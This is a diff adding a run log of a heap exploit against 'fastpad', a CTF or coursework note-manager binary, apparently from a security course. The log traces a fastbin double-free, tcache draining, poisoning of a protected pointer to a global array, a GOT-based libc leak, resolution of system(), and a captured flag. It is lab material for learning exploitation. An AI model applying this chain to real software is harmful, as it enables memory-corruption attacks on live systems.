@@ -1,0 +1,39 @@
+############################################################
+# FastPad (2B extra)  --  reference exploit, single full run
+# host: Linux 6.18.58.1-microsoft-standard-WSL2 x86_64
+# date: 2026-12-10 20:36:29 CST
+# cwd : /mnt/f/软件系统与安全/_exp2_work/2b_extra/src/exp
+# cmd : python3 exp.py
+############################################################
+[x] Starting local process './fastpad'
+[+] Starting local process './fastpad': pid 1706
+[*] A (idx7) = 0x51285b0
+[*] B (idx8) = 0x5128620
+[*] gap B-A  = 0x70
+[*] /bin/sh chunk = 0x5128690
+[*] tcache[0x70] is now full (7/7)
+[*] fastbin[0x70] = A -> B -> A
+[*] tcache drained, tcache count = 0
+[*] A returned; A->next poisoned -> 0x4040a0 (protected)
+[*] malloc() returned &notes[0] = 0x4040a0
+[*] printf@GOT = 0x740edf8606f0
+[*] libc base   = 0x740edf800000
+[*] system      = 0x740edf850d70
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 52B
+[x] Receiving all data: 168B
+[+] Receiving all data: Done (168B)
+[*] Stopped process './fastpad' (pid 1706)
+flag{FastPad_fastbin_dup_tcache_stash_GOT_2b_extra}
+[+] note 2 deleted
+
+===== FastPad v1.0 =====
+ 1. create note
+ 2. edit note
+ 3. show note
+ 4. delete note
+ 5. exit
+> [+] flag captured
+
+[run_exp.log] exploit exit code = 0
